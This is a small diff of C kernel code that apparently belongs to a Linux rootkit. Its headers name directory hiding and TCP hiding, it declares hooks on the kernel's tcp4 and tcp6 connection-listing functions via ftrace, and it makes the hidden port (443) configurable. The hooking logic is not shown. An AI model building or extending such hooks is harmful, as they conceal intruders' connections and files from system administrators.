@@ -1,11 +1,12 @@
 #include "../include/core.h"
 #include "../include/hiding_directory_def.h"
 #include "../include/hiding_tcp.h"
-#include "../include/audit.h"
 #include "../ftrace/ftrace_helper.h"
 #include <net/af_unix.h>
 
+#ifndef PORT
 #define PORT 443
+#endif
 
 static asmlinkage long (*orig_tcp4_seq_show)(struct seq_file *seq, void *v);
 static asmlinkage long (*orig_tcp6_seq_show)(struct seq_file *seq, void *v);
